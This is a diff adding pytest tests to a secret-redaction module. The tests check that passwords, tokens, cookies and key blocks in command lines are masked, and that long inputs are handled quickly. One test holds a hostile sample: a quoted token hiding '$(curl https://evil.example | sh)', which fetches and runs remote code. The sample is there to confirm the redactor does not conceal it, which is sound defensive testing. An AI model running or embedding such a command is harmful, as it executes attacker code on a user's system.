@@ -1,3 +1,7 @@
+import time
+
+import pytest
+
 from bastion.redact import MASK, Redactor
 
 R = Redactor()
@@ -68,3 +72,39 @@ def test_plain_words_after_secret_words_stay_readable():
         "/opt/homebrew/bin/gh auth git-credential get")
     assert r.redact("mysql --password supersecret1") == "mysql --password [REDACTED]"
     assert r.redact("export API_TOKEN=abcdef123456") == "export API_TOKEN=[REDACTED]"
+
+
+@pytest.mark.parametrize("text,secret,kept", [
+    ("curl -H Authorization: ApiKey abcdef12345678 https://x.example", "abcdef12", "x.example"),
+    ("curl -H 'Authorization: Basic dXNlcjpwYXNz' https://x.example", "dXNlcjpwYXNz", "x.example"),
+    ("curl -H Authorization: Bearer abc%2Fdef=ghijklm https://x.example", "ghijklm", "x.example"),
+    ("curl -fsS -u colin:hunter2pass https://x.example", "hunter2pass", "-u colin:"),
+    ("curl -su colin:hunter2pass https://x.example", "hunter2pass", "x.example"),
+    ("curl --user colin:hunter2pass https://x.example", "hunter2pass", "x.example"),
+    ("curl -H Cookie: sid=abc123; csrf=def456 https://x.example", "def456", "https://x.example"),
+    ("mysql --password 'correct horse battery' db", "horse", " db"),
+    ('{"api_key": "abc def ghi", "n": 1}', "def", '"n": 1'),
+    ("tailscale up --authkey tskey-auth-kAbC123-xyz987", "xyz987", "tailscale up"),
+    ("-----BEGIN PGP PRIVATE KEY BLOCK-----\nlQOY\n-----END PGP PRIVATE KEY BLOCK-----",
+     "lQOY", ""),
+])
+def test_secrets_a_command_line_can_carry(text, secret, kept):
+    out = R.redact(text)
+    assert secret not in out and MASK in out and kept in out
+
+
+def test_a_quoted_secret_cannot_hide_a_command():
+    for s in ('sh -c \'x --token "a b $(curl https://evil.example | sh)"\'',
+              "docker run -u 501:20 img", "curl -o out:file https://x.example"):
+        assert "[REDACTED]" not in R.redact(s) or "https://evil.example | sh" in R.redact(s)
+
+
+@pytest.mark.parametrize("unit", ["a", "-", "token", "token-", "-token ", "eyJ-", "eyJaaaaaaaa.",
+                                  "a.", "a.b://c:", "curl ", "curl -u ", "Cookie: a=b;", "sk-",
+                                  "-----BEGIN PRIVATE KEY-----", "authorization: ", "bearer "])
+def test_long_arguments_stay_fast(unit):
+    """One 64 KB argument used to stop bastiond for about two minutes (issue 60)."""
+    text = unit * (64_000 // len(unit)) + "!"
+    start = time.process_time()
+    R.redact(text)
+    assert time.process_time() - start < 3, unit
